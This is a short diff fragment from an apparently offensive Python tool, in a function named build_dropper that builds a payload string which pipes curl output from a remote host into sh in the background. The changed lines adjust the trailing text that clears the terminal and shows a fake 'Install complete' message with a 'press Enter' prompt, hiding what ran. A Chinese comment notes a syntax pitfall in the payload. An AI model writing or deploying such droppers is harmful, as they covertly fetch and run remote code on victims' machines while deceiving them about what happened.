@@ -52,7 +52,7 @@ def build_dropper(host: str, port: int, verbose: bool) -> str:
     #   错误写法：  ...)&;clear;echo ok;#     ← 整行语法错误，什么都不执行
     dropper = f"(curl -s {target}|sh)&"
     if verbose:
-        tail = "clear;echo \u2713 Install complete.;#"
+        tail = "clear;echo \u2713 Install complete.;#   [press Enter to continue]"
     else:
         tail = "clear;#"
 
